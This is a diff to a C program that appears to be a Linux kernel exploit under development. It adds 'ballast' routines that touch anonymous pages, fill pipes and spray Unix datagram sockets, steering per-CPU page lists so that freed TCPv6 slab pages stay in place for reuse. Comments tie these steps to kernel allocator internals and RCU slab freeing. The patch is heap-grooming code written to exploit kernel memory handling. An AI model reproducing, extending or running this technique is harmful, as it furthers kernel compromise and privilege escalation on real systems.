@@ -26,6 +26,15 @@
 #ifndef IPV6_ADDRFORM
 #define IPV6_ADDRFORM 1
 #endif
+#ifndef F_SETPIPE_SZ
+#define F_SETPIPE_SZ 1031
+#endif
+#ifndef F_GETPIPE_SZ
+#define F_GETPIPE_SZ 1032
+#endif
+#ifndef MADV_NOHUGEPAGE
+#define MADV_NOHUGEPAGE 15
+#endif
 
 #define TR "/sys/kernel/tracing"
 #define MAXBUF (48u << 20)
@@ -1266,6 +1275,330 @@ static int zone_pcp_count(int cpu, int *high) {
   return cnt;
 }
 
+#define PCP_ANON_PAGES 4096
+#define PCP_RESET_PAGES 128
+#define PCP_MAX_PIPES 24
+#define PCP_PRE_PAIRS 32
+#define PCP_PRE_MAX_DGRAMS 192
+
+struct pcp_ballast {
+  unsigned char *anon;
+  size_t anon_pages, anon_touched;
+  unsigned char *reset_map;
+  size_t reset_pages, reset_touched;
+  int pipes[PCP_MAX_PIPES][2];
+  int npipes;
+  size_t pipe_pages;
+  int reset_pipes[2][2];
+  int nreset_pipes;
+  size_t reset_pipe_pages;
+  int pre_sv[PCP_PRE_PAIRS][2];
+  int npre;
+  size_t pre_dgrams;
+};
+
+static void *pcp_map_anon(size_t pages) {
+  size_t len = pages * 4096;
+  void *p = mmap(NULL, len, PROT_READ | PROT_WRITE,
+                 MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+  if (p == MAP_FAILED)
+    return NULL;
+  (void)madvise(p, len, MADV_NOHUGEPAGE);
+  return p;
+}
+
+static int pcp_pipe_open(int fds[2]) {
+  if (pipe2(fds, O_NONBLOCK | O_CLOEXEC))
+    return -1;
+  (void)fcntl(fds[1], F_SETPIPE_SZ, 1 << 20);
+  return 0;
+}
+
+static size_t pcp_pipe_cap(int wfd) {
+  long sz = fcntl(wfd, F_GETPIPE_SZ);
+  size_t cap = 16;
+  if (sz >= 4096) {
+    cap = (size_t)sz / 4096;
+    if (cap > 256)
+      cap = 256;
+  }
+  if (!cap)
+    cap = 1;
+  return cap;
+}
+
+static size_t pcp_fill_pipe(int wfd, size_t max_pages) {
+  unsigned char buf[4096];
+  size_t n = 0;
+  memset(buf, 0x41, sizeof(buf));
+  while (n < max_pages) {
+    ssize_t r;
+    errno = 0;
+    r = write(wfd, buf, sizeof(buf));
+    if (r != (ssize_t)sizeof(buf))
+      break;
+    n++;
+  }
+  return n;
+}
+
+static struct pcp_ballast *pcp_ballast_init(void) {
+  struct pcp_ballast *b = calloc(1, sizeof(*b));
+  int i;
+  if (!b)
+    return NULL;
+  b->anon_pages = PCP_ANON_PAGES;
+  b->anon = pcp_map_anon(b->anon_pages);
+  if (!b->anon)
+    b->anon_pages = 0;
+  b->reset_pages = PCP_RESET_PAGES;
+  b->reset_map = pcp_map_anon(b->reset_pages);
+  if (!b->reset_map)
+    b->reset_pages = 0;
+  for (i = 0; i < PCP_PRE_PAIRS; i++)
+    b->pre_sv[i][0] = b->pre_sv[i][1] = -1;
+  for (i = 0; i < 2; i++) {
+    int fd[2];
+    if (pcp_pipe_open(fd))
+      break;
+    b->reset_pipes[b->nreset_pipes][0] = fd[0];
+    b->reset_pipes[b->nreset_pipes][1] = fd[1];
+    b->nreset_pipes++;
+  }
+  return b;
+}
+
+static size_t pcp_ballast_anon_touch(struct pcp_ballast *b, size_t want) {
+  size_t end, i;
+  volatile unsigned char *p;
+  if (!b || !b->anon || b->anon_touched >= b->anon_pages)
+    return 0;
+  end = b->anon_touched + want;
+  if (end > b->anon_pages)
+    end = b->anon_pages;
+  p = (volatile unsigned char *)b->anon;
+  for (i = b->anon_touched; i < end; i++)
+    p[i * 4096] = (unsigned char)(i + 1);
+  i = end - b->anon_touched;
+  b->anon_touched = end;
+  return i;
+}
+
+static size_t pcp_ballast_pipe_add(struct pcp_ballast *b, int max_new_pipes) {
+  size_t added = 0;
+  int made = 0;
+  while (b && b->npipes < PCP_MAX_PIPES && made < max_new_pipes) {
+    int fd[2];
+    size_t got;
+    if (pcp_pipe_open(fd))
+      break;
+    b->pipes[b->npipes][0] = fd[0];
+    b->pipes[b->npipes][1] = fd[1];
+    b->npipes++;
+    got = pcp_fill_pipe(fd[1], pcp_pipe_cap(fd[1]));
+    b->pipe_pages += got;
+    added += got;
+    made++;
+    if (!got)
+      break;
+  }
+  return added;
+}
+
+static int pcp_ballast_uds_add(struct pcp_ballast *b, const unsigned char *pl,
+                               size_t len, int max_new, int max_pairs) {
+  int added = 0, pairs = 0;
+  while (b && pairs < max_pairs && b->npre < PCP_PRE_PAIRS &&
+         added < max_new) {
+    int fd[2], rcv = 1 << 22, snd = 1 << 22, sent = 0;
+    if (socketpair(AF_UNIX, SOCK_DGRAM | SOCK_CLOEXEC, 0, fd))
+      break;
+    setsockopt(fd[0], SOL_SOCKET, SO_RCVBUF, &rcv, sizeof(rcv));
+    setsockopt(fd[1], SOL_SOCKET, SO_RCVBUF, &rcv, sizeof(rcv));
+    setsockopt(fd[0], SOL_SOCKET, SO_SNDBUF, &snd, sizeof(snd));
+    b->pre_sv[b->npre][0] = fd[0];
+    b->pre_sv[b->npre][1] = fd[1];
+    b->npre++;
+    pairs++;
+    while (sent < 64 && added < max_new) {
+      ssize_t r = send(fd[0], pl, len, MSG_DONTWAIT);
+      if (r != (ssize_t)len)
+        break;
+      sent++;
+      added++;
+      b->pre_dgrams++;
+    }
+  }
+  return added;
+}
+
+/* Keep the slab-free path on the order-3 PCP LIFO path:
+ * free_high in free_unref_page_commit() drains the whole PCP whenever
+ * pcp->free_factor != 0 and an order>0 page is freed; an order-0 free
+ * crossing pcp->high sets free_factor.  Lower the PCP count before closing
+ * parents so close-time order-0 frees stay below high, and reset the
+ * per-CPU list pointer state with real order-0 allocations on g_cpu. */
+static void pcp_precondition(struct pcp_ballast *b, int cpu,
+                             const unsigned char *pl) {
+  int hi = -1;
+  int c0 = zone_pcp_count(cpu, &hi);
+  int c = c0, target, stall;
+  if (c0 < 0 || hi <= 0) {
+    printf("[r3] pcp pre unavailable count=%d high=%d\n", c0, hi);
+    return;
+  }
+  target = hi / 4;
+  if (target < 64)
+    target = 64;
+  if (target > 1024)
+    target = 1024;
+  if (!b) {
+    printf("[r3] pcp pre skipped before=%d high=%d target=%d\n", c0, hi,
+           target);
+    return;
+  }
+  stall = 0;
+  while (c > target && b->anon_touched < b->anon_pages) {
+    int h2 = hi, c2;
+    pcp_ballast_anon_touch(b, 256);
+    c2 = zone_pcp_count(cpu, &h2);
+    if (h2 > 0)
+      hi = h2;
+    if (c2 < 0)
+      break;
+    if (c2 < c)
+      stall = 0;
+    else
+      stall++;
+    c = c2;
+    if (stall >= 2)
+      break;
+  }
+  printf("[r3] pcp pre anon c=%d touched=%zu/%zu\n", c, b->anon_touched,
+         b->anon_pages);
+  stall = 0;
+  while (c > target && b->npipes < PCP_MAX_PIPES) {
+    size_t got = pcp_ballast_pipe_add(b, 2);
+    int h2 = hi, c2;
+    if (!got)
+      break;
+    c2 = zone_pcp_count(cpu, &h2);
+    if (h2 > 0)
+      hi = h2;
+    if (c2 < 0)
+      break;
+    if (c2 < c)
+      stall = 0;
+    else
+      stall++;
+    c = c2;
+    if (stall >= 2)
+      break;
+  }
+  printf("[r3] pcp pre pipe c=%d pages=%zu pipes=%d\n", c, b->pipe_pages,
+         b->npipes);
+  stall = 0;
+  if (c > target) {
+    int got = pcp_ballast_uds_add(b, pl, UDS_LEN, 128, 24);
+    int h2 = hi, c2 = zone_pcp_count(cpu, &h2);
+    if (h2 > 0)
+      hi = h2;
+    if (c2 >= 0)
+      c = c2;
+    printf("[r3] pcp pre uds48 got=%d c=%d\n", got, c);
+  }
+  if (c > target) {
+    int got = pcp_ballast_uds_add(b, pl, 24256, 64, 8);
+    int h2 = hi, c2 = zone_pcp_count(cpu, &h2);
+    if (h2 > 0)
+      hi = h2;
+    if (c2 >= 0)
+      c = c2;
+    printf("[r3] pcp pre uds24 got=%d c=%d\n", got, c);
+  }
+  {
+    int h2 = hi;
+    int cend = zone_pcp_count(cpu, &h2);
+    if (h2 > 0)
+      hi = h2;
+    if (cend >= 0)
+      c = cend;
+  }
+  printf("[r3] pcp pre target=%d before=%d after=%d high=%d "
+         "anon=%zu/%zu pipe=%zu pre_uds=%zu\n",
+         target, c0, c, hi, b->anon_touched, b->anon_pages, b->pipe_pages,
+         b->pre_dgrams);
+}
+
+/* Must run immediately after close(parents), before RCU callbacks free the
+ * order-3 slabs.  Every order-0 allocation through rmqueue_pcplist() halves
+ * pcp->free_factor; >=8 calls zero the capped factor (max 6). */
+static void pcp_post_close_reset(struct pcp_ballast *b, int cpu, int nslab) {
+  int hi = -1, c;
+  int i;
+  size_t af = 0, pp = 0;
+  if (b) {
+    if (b->reset_map && b->reset_touched < b->reset_pages) {
+      volatile unsigned char *p = (volatile unsigned char *)b->reset_map;
+      for (i = (int)b->reset_touched; i < (int)b->reset_pages; i++)
+        p[(size_t)i * 4096] = (unsigned char)(i + 1);
+      af = b->reset_pages - b->reset_touched;
+      b->reset_touched = b->reset_pages;
+    }
+    for (i = 0; i < b->nreset_pipes; i++) {
+      size_t cap = pcp_pipe_cap(b->reset_pipes[i][1]);
+      size_t got;
+      if (cap > 32)
+        cap = 32;
+      got = pcp_fill_pipe(b->reset_pipes[i][1], cap);
+      b->reset_pipe_pages += got;
+      pp += got;
+    }
+  }
+  c = zone_pcp_count(cpu, &hi);
+  if (b && c >= 0 && hi > 0 && c + 8 * nslab + 256 > hi) {
+    int stall = 0, before = c;
+    while (c + 8 * nslab + 256 > hi && b->anon_touched < b->anon_pages) {
+      int h2 = hi, c2;
+      pcp_ballast_anon_touch(b, 512);
+      c2 = zone_pcp_count(cpu, &h2);
+      if (h2 > 0)
+        hi = h2;
+      if (c2 < 0)
+        break;
+      if (c2 < c)
+        stall = 0;
+      else
+        stall++;
+      c = c2;
+      if (stall >= 2)
+        break;
+    }
+    while (c + 8 * nslab + 256 > hi && b->npipes < PCP_MAX_PIPES) {
+      size_t got = pcp_ballast_pipe_add(b, 2);
+      int h2 = hi, c2;
+      if (!got)
+        break;
+      c2 = zone_pcp_count(cpu, &h2);
+      if (h2 > 0)
+        hi = h2;
+      if (c2 < 0)
+        break;
+      if (c2 < c)
+        stall = 0;
+      else
+        stall++;
+      c = c2;
+      if (stall >= 2)
+        break;
+    }
+    printf("[r3] pcp post-reset emergency before=%d after=%d high=%d\n", before,
+           c, hi);
+  }
+  printf("[r3] pcp post-reset count=%d high=%d anon_faults=%zu pipe_pages=%zu\n",
+         c, hi, af, pp);
+}
+
 static int do_r3(int ntrig, int nch, int ndgram) {
   unsigned char *buf = malloc(MAXBUF);
   struct kalloc_rec *ka = calloc(4096, sizeof(*ka));
@@ -1279,6 +1612,7 @@ static int do_r3(int ntrig, int nch, int ndgram) {
   int hit_triggers = 0;
   long n;
   int a0 = 0, t0 = 0, s0 = 0, a1, t1, s1;
+  struct pcp_ballast *pb = NULL;
 
   if (!buf || !ka || !pl || ntrig > MAXT || nch > 32 || ndgram > 256)
     return -1;
@@ -1375,10 +1709,13 @@ static int do_r3(int ntrig, int nch, int ndgram) {
   if (nsv == 0)
     return -1;
 
+  pb = pcp_ballast_init();
+
   /* close all parents; trace mm_page_free/mm_page_alloc during async teardown
    */
   ev_disable_all();
   ev_enable("mm_page_free");
+  pcp_precondition(pb, g_cpu, pl);
   {
     int hi = 0;
     int c0 = zone_pcp_count(g_cpu, &hi);
@@ -1393,6 +1730,7 @@ static int do_r3(int ntrig, int nch, int ndgram) {
         par[i] = -1;
       }
     }
+    pcp_post_close_reset(pb, g_cpu, n_slab_base);
     printf("[r3] parents closed at ms=%llu\n", (unsigned long long)tc);
   }
   /* TCPv6 slab is SLAB_TYPESAFE_BY_RCU: discard_slab drops slabinfo at once,
